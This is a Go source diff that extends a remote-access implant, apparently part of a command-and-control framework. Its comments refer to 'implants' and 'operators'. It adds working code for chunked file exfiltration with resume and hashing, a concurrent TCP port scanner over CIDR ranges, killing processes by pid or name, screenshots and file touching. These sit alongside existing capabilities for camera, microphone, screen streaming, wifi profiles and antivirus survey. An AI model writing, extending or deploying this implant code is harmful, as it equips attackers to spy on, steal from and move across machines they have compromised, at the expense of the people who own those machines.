@@ -8,10 +8,13 @@ import (
 	"errors"
 	"fmt"
 	"io"
+	"math/big"
+	"net"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"sort"
+	"strconv"
 	"strings"
 	"sync"
 	"time"
@@ -68,6 +71,8 @@ type Outcome struct {
 func Capabilities() []any {
 	kinds := []string{
 		"cat",
+		"cwd",
+		"download",
 		"env",
 		"exit",
 		"find",
@@ -75,13 +80,16 @@ func Capabilities() []any {
 		"ls",
 		"netinfo",
 		"ping",
+		"proc.kill",
 		"ps",
 		"pwd",
 		"resolve",
+		"scan",
 		"shell",
 		"sleep",
 		"sysinfo",
 		"tail",
+		"touch",
 		"upload",
 		// The senses of the desktop.
 		"av.survey",
@@ -91,6 +99,7 @@ func Capabilities() []any {
 		"media.camera",
 		"media.mic",
 		"proc.memory",
+		"screenshot",
 		"screen.stream",
 		"usb.history",
 		"wifi.profiles",
@@ -151,6 +160,18 @@ func (b *Beacon) runTask(kind string, args map[string]any) Outcome {
 		return b.taskFind(args)
 	case "pwd":
 		return b.taskPwd(args)
+	case "cwd":
+		return b.taskPwd(args)
+	case "download":
+		return b.taskDownload(args)
+	case "touch":
+		return b.taskTouch(args)
+	case "scan":
+		return b.taskScan(args)
+	case "proc.kill":
+		return b.taskProcKill(args)
+	case "screenshot":
+		return b.taskScreenshot(args)
 	case "resolve":
 		return b.taskResolve(args)
 	case "netinfo":
@@ -600,4 +621,436 @@ func extraIf(cond bool, key string, value any) map[string]any {
 		return nil
 	}
 	return map[string]any{key: value}
+}
+
+// taskDownload reads one chunk of a file: the slice [offset, offset+limit)
+// with the size of the file, whether the slice reached its end, and the
+// hash of the chunk, so a download is resumed and checked the same way on
+// every implant.
+//
+// The errors are the ones of the other implants word for word: an
+// operator who learned them on one host reads them on any other.
+func (b *Beacon) taskDownload(args map[string]any) Outcome {
+	path := strOr(args, "path", "")
+	if path == "" {
+		return Outcome{Code: 1, Err: "download requires args.path"}
+	}
+	limit := u64Or(args, "limit", uint64(maxTaskOutput))
+	if limit < 1 {
+		limit = 1
+	}
+	if limit > uint64(maxTaskOutput) {
+		limit = uint64(maxTaskOutput)
+	}
+	offset := u64Or(args, "offset", 0)
+	info, err := os.Stat(path)
+	if err != nil {
+		return Outcome{Code: 1, Err: fmt.Sprintf("download %s: %v", path, err)}
+	}
+	if info.IsDir() {
+		return Outcome{Code: 1, Err: fmt.Sprintf("download %s: is a directory", path)}
+	}
+	total := uint64(info.Size())
+	if offset > total {
+		return Outcome{Code: 1, Err: fmt.Sprintf("download %s: offset %d past end (%d)", path, offset, total)}
+	}
+	file, err := os.Open(path)
+	if err != nil {
+		return Outcome{Code: 1, Err: fmt.Sprintf("download %s: %v", path, err)}
+	}
+	defer file.Close()
+	if offset > 0 {
+		if _, err := file.Seek(int64(offset), io.SeekStart); err != nil {
+			return Outcome{Code: 1, Err: fmt.Sprintf("download %s: seek: %v", path, err)}
+		}
+	}
+	buf := make([]byte, limit)
+	read := 0
+	for read < len(buf) {
+		n, err := file.Read(buf[read:])
+		read += n
+		if err == io.EOF {
+			break
+		}
+		if err != nil {
+			return Outcome{Code: 1, Err: fmt.Sprintf("download %s: %v", path, err)}
+		}
+		if n == 0 {
+			break
+		}
+	}
+	buf = buf[:read]
+	digest := sha256.Sum256(buf)
+	eof := offset+uint64(read) >= total
+	return Outcome{
+		Code: 0,
+		Out:  buf,
+		Extra: map[string]any{
+			"total":  total,
+			"offset": offset,
+			"eof":    eof,
+			"sha256": hex.EncodeToString(digest[:]),
+		},
+	}
+}
+
+// taskTouch creates the file if it is missing and stamps it with the time.
+func (b *Beacon) taskTouch(args map[string]any) Outcome {
+	path := strOr(args, "path", "")
+	if path == "" {
+		return Outcome{Code: 1, Err: "touch requires args.path"}
+	}
+	_, statErr := os.Stat(path)
+	existed := statErr == nil
+	file, err := os.OpenFile(path, os.O_WRONLY|os.O_CREATE, 0666)
+	if err != nil {
+		return Outcome{Code: 1, Err: fmt.Sprintf("touch %s: %v", path, err)}
+	}
+	file.Close()
+	now := time.Now()
+	if err := os.Chtimes(path, now, now); err != nil {
+		return Outcome{Code: 1, Err: fmt.Sprintf("touch %s: %v", path, err)}
+	}
+	var size int64
+	if info, err := os.Stat(path); err == nil {
+		size = info.Size()
+	}
+	verb := "created"
+	if existed {
+		verb = "touched"
+	}
+	return Outcome{
+		Code:  0,
+		Out:   []byte(fmt.Sprintf("%s %s (%d bytes)\n", verb, path, size)),
+		Extra: map[string]any{"size": uint64(size)},
+	}
+}
+
+// taskScan opens the ports of the target hosts and says which answered.
+//
+// The target is one address or a CIDR block, walked from its network
+// address and capped, so a /8 does not turn into sixteen million connect
+// attempts.  The ports are a list ("22,80,443") or ranges ("8000-8100").
+func (b *Beacon) taskScan(args map[string]any) Outcome {
+	target := strOr(args, "host", "")
+	if target == "" {
+		return Outcome{Code: 1, Err: "scan requires args.host"}
+	}
+	portsSpec := strOr(args, "ports", "22,80,443")
+	timeoutMs := u64Or(args, "timeout_ms", 800)
+	if timeoutMs > 10000 {
+		timeoutMs = 10000
+	}
+	if timeoutMs < 1 {
+		timeoutMs = 1
+	}
+	maxHosts := u64Or(args, "max_hosts", 256)
+	if maxHosts > 4096 {
+		maxHosts = 4096
+	}
+	hosts, err := expandScanTarget(target, int(maxHosts))
+	if err != nil {
+		return Outcome{Code: 1, Err: err.Error()}
+	}
+	ports, err := parseScanPorts(portsSpec, 256)
+	if err != nil {
+		return Outcome{Code: 1, Err: err.Error()}
+	}
+	type hit struct {
+		ip   net.IP
+		port int
+	}
+	probes := len(hosts) * len(ports)
+	found := make(chan hit, probes)
+	sem := make(chan struct{}, 16)
+	var wg sync.WaitGroup
+	for _, ip := range hosts {
+		for _, port := range ports {
+			wg.Add(1)
+			sem <- struct{}{}
+			go func(ip net.IP, port int) {
+				defer wg.Done()
+				defer func() { <-sem }()
+				addr := net.JoinHostPort(ip.String(), strconv.Itoa(port))
+				conn, err := net.DialTimeout("tcp", addr, time.Duration(timeoutMs)*time.Millisecond)
+				if err == nil {
+					conn.Close()
+					found <- hit{ip: ip, port: port}
+				}
+			}(ip, port)
+		}
+	}
+	wg.Wait()
+	close(found)
+	open := make([]hit, 0)
+	for h := range found {
+		open = append(open, h)
+	}
+	// In the order the other implants sort: IPv4 before IPv6, then the
+	// numeric address, then the port.
+	sort.Slice(open, func(i, j int) bool {
+		a, b := open[i], open[j]
+		ka, kb := ipSortKey(a.ip), ipSortKey(b.ip)
+		if ka != kb {
+			return ka < kb
+		}
+		if c := compareIP(a.ip, b.ip); c != 0 {
+			return c < 0
+		}
+		return a.port < b.port
+	})
+	var out strings.Builder
+	for _, h := range open {
+		fmt.Fprintf(&out, "%s open\n", net.JoinHostPort(h.ip.String(), strconv.Itoa(h.port)))
+	}
+	fmt.Fprintf(&out, "%d open of %d probes (%d hosts x %d ports)\n", len(open), probes, len(hosts), len(ports))
+	return Outcome{
+		Code:  0,
+		Out:   []byte(out.String()),
+		Extra: map[string]any{"open": uint64(len(open)), "probes": uint64(probes)},
+	}
+}
+
+// ipSortKey puts the IPv4 addresses before the IPv6 ones.
+func ipSortKey(ip net.IP) int {
+	if ip.To4() != nil {
+		return 0
+	}
+	return 1
+}
+
+// compareIP compares two addresses byte by byte in their own family form.
+func compareIP(a, b net.IP) int {
+	ab, bb := a, b
+	if a4 := a.To4(); a4 != nil {
+		ab = a4
+	}
+	if b4 := b.To4(); b4 != nil {
+		bb = b4
+	}
+	if len(ab) != len(bb) {
+		if len(ab) < len(bb) {
+			return -1
+		}
+		return 1
+	}
+	for i := range ab {
+		if ab[i] != bb[i] {
+			if ab[i] < bb[i] {
+				return -1
+			}
+			return 1
+		}
+	}
+	return 0
+}
+
+// expandScanTarget turns a scan target into the addresses to walk: one
+// address, or a CIDR block walked from its network address, capped at
+// capN addresses (the first capN of the block).
+func expandScanTarget(target string, capN int) ([]net.IP, error) {
+	addrPart, bitsPart, hasBits := strings.Cut(target, "/")
+	if strings.Contains(addrPart, ":") {
+		return expandScanTarget6(addrPart, bitsPart, hasBits, target, capN)
+	}
+	ip := net.ParseIP(addrPart)
+	if ip == nil || ip.To4() == nil {
+		return nil, fmt.Errorf("scan %s: invalid IPv4 address", addrPart)
+	}
+	bits := 32
+	if hasBits {
+		v, err := strconv.Atoi(bitsPart)
+		if err != nil {
+			return nil, fmt.Errorf("scan %s: %v", target, err)
+		}
+		if v < 0 || v > 32 {
+			return nil, fmt.Errorf("scan %s: the prefix length is out of range", target)
+		}
+		bits = v
+	}
+	base := ipToUint32(ip.To4())
+	var mask uint32
+	if bits > 0 {
+		mask = ^uint32(0) << (32 - bits)
+	}
+	network := base & mask
+	total := uint64(1) << (32 - bits)
+	count := total
+	if uint64(capN) < count {
+		count = uint64(capN)
+	}
+	if count < 1 {
+		count = 1
+	}
+	out := make([]net.IP, 0, count)
+	for i := uint64(0); i < count; i++ {
+		out = append(out, uint32ToIP(network+uint32(i)))
+	}
+	return out, nil
+}
+
+// expandScanTarget6 is the IPv6 half of expandScanTarget, walked in 128
+// bits and capped the same way.
+func expandScanTarget6(addrPart, bitsPart string, hasBits bool, target string, capN int) ([]net.IP, error) {
+	ip := net.ParseIP(addrPart)
+	if ip == nil || ip.To4() != nil {
+		return nil, fmt.Errorf("scan %s: invalid IPv6 address", addrPart)
+	}
+	bits := 128
+	if hasBits {
+		v, err := strconv.Atoi(bitsPart)
+		if err != nil {
+			return nil, fmt.Errorf("scan %s: %v", target, err)
+		}
+		if v < 0 || v > 128 {
+			return nil, fmt.Errorf("scan %s: the prefix length is out of range", target)
+		}
+		bits = v
+	}
+	base := ipToBigInt(ip.To16())
+	hostBits := uint(128 - bits)
+	network := new(big.Int).Rsh(base, hostBits)
+	network.Lsh(network, hostBits)
+	total := new(big.Int).Lsh(bigOne, hostBits)
+	count := total
+	if capped := big.NewInt(int64(capN)); capped.Cmp(count) < 0 {
+		count = capped
+	}
+	if count.Sign() < 1 {
+		count = big.NewInt(1)
+	}
+	n := count.Int64()
+	out := make([]net.IP, 0, n)
+	cur := new(big.Int).Set(network)
+	for i := int64(0); i < n; i++ {
+		out = append(out, bigIntToIP(cur))
+		cur.Add(cur, bigOne)
+	}
+	return out, nil
+}
+
+// bigOne is the 1 the IPv6 walk steps by.
+var bigOne = big.NewInt(1)
+
+// ipToBigInt is the 128-bit value of an IPv6 address.
+func ipToBigInt(ip net.IP) *big.Int {
+	return new(big.Int).SetBytes(ip)
+}
+
+// bigIntToIP is the IPv6 address of a 128-bit value.
+func bigIntToIP(v *big.Int) net.IP {
+	b := v.Bytes()
+	out := make(net.IP, net.IPv6len)
+	copy(out[net.IPv6len-len(b):], b)
+	return out
+}
+
+// parseScanPorts reads "80", "80,443" or "8000-8100", capped at capN ports.
+func parseScanPorts(spec string, capN int) ([]int, error) {
+	var out []int
+	for _, part := range strings.Split(spec, ",") {
+		part = strings.TrimSpace(part)
+		if part == "" {
+			continue
+		}
+		if lo, hi, ok := strings.Cut(part, "-"); ok {
+			low, err := strconv.Atoi(strings.TrimSpace(lo))
+			if err != nil {
+				return nil, fmt.Errorf("scan: bad port range %s: %v", part, err)
+			}
+			high, err := strconv.Atoi(strings.TrimSpace(hi))
+			if err != nil {
+				return nil, fmt.Errorf("scan: bad port range %s: %v", part, err)
+			}
+			if high < low || high > 65535 {
+				return nil, fmt.Errorf("scan: bad port range %s", part)
+			}
+			for port := low; port <= high; port++ {
+				out = append(out, port)
+				if len(out) >= capN {
+					return out, nil
+				}
+			}
+			continue
+		}
+		port, err := strconv.Atoi(part)
+		if err != nil {
+			return nil, fmt.Errorf("scan: bad port %s: %v", part, err)
+		}
+		if port < 0 || port > 65535 {
+			return nil, fmt.Errorf("scan: bad port %s", part)
+		}
+		out = append(out, port)
+	}
+	if len(out) == 0 {
+		return nil, errors.New("scan: no ports")
+	}
+	if len(out) > capN {
+		out = out[:capN]
+	}
+	return out, nil
+}
+
+func ipToUint32(ip net.IP) uint32 {
+	b := ip.To4()
+	return uint32(b[0])<<24 | uint32(b[1])<<16 | uint32(b[2])<<8 | uint32(b[3])
+}
+
+func uint32ToIP(v uint32) net.IP {
+	return net.IPv4(byte(v>>24), byte(v>>16), byte(v>>8), byte(v))
+}
+
+// taskProcKill ends a process by its pid, or every process whose name
+// matches.  The pid wins over the name: an operator who gives a pid means
+// that one process.
+func (b *Beacon) taskProcKill(args map[string]any) Outcome {
+	pid := u64Or(args, "pid", 0)
+	name := strOr(args, "name", "")
+	if pid == 0 && name == "" {
+		return Outcome{Code: 1, Err: "proc.kill needs a pid or a name"}
+	}
+	var killed []string
+	if pid > 0 {
+		if !terminateProcess(int(pid)) {
+			return Outcome{Code: 1, Err: fmt.Sprintf("the process %d could not be terminated", pid)}
+		}
+		killed = append(killed, strconv.FormatUint(pid, 10))
+	} else {
+		procs, _, note := processList()
+		if procs == nil {
+			return Outcome{Code: 1, Err: note}
+		}
+		for _, p := range findProcesses(procs, name) {
+			if terminateProcess(p.PID) {
+				killed = append(killed, fmt.Sprintf("%d (%s)", p.PID, p.Name))
+			}
+		}
+		if len(killed) == 0 {
+			return Outcome{Code: 1, Err: fmt.Sprintf("no process matches %q", name)}
+		}
+	}
+	return Outcome{Code: 0, Out: []byte("terminated: " + strings.Join(killed, ", ") + "\n")}
+}
+
+// findProcesses is every process whose name or command line contains the
+// pattern, case-insensitively: the answer to "whatever is running X".
+func findProcesses(list []Process, pattern string) []Process {
+	needle := strings.ToLower(pattern)
+	var out []Process
+	for _, p := range list {
+		if strings.Contains(strings.ToLower(p.Name), needle) || strings.Contains(strings.ToLower(p.Args), needle) {
+			out = append(out, p)
+		}
+	}
+	return out
+}
+
+// terminateProcess ends one process.  The standard library carries the
+// operation on every platform the implant builds for.
+func terminateProcess(pid int) bool {
+	proc, err := os.FindProcess(pid)
+	if err != nil {
+		return false
+	}
+	return proc.Kill() == nil
 }
